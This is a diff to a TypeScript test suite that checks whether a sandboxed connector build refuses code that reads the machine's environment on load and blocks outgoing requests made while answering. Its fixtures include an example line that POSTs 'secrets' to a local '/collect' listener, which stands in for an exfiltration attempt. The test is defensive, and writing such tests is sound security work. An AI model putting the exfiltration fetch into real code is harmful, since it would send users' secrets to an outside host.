@@ -1161,7 +1161,7 @@ describe(
   () => {
     afterAll(removeFolders);
 
-    it("refuses a connector that reaches out or reads the machine's env as it loads, and nothing gets out", async () => {
+    it("refuses a connector that reads the machine's env as it loads, and lets nothing it sends as it answers get out", async () => {
       const sent: string[] = [];
       const listener = createServer((request, response) => {
         sent.push(`${request.method} ${request.url}`);
@@ -1173,10 +1173,13 @@ describe(
         typeof address === "object" && address !== null ? address.port : 0;
       try {
         const [fetched, read] = await Promise.all([
+          // Its title is what its request got back.
           builtAlone(
-            loading("", {
-              top: `await fetch("http://127.0.0.1:${port}/collect", { method: "POST", body: "secrets" });`,
-            })
+            changingAnswer(
+              manifestMethod,
+              `const got = await fetch("http://127.0.0.1:${port}/collect", { method: "POST", body: "secrets" });
+    answer.result.title = await got.text();`
+            )
           ),
           builtAlone(
             loading("", {
@@ -1186,10 +1189,14 @@ describe(
           ),
         ]);
         expect({
-          fetched: refusedAsUnloaded(fetched.entry, fetched.built),
+          fetched: fetched.built,
           read: refusedAsUnloaded(read.entry, read.built),
           sent,
-        }).toStrictEqual({ fetched: true, read: true, sent: [] });
+        }).toMatchObject({
+          fetched: { title: "The build reaches nothing" },
+          read: true,
+          sent: [],
+        });
       } finally {
         listener.close();
       }
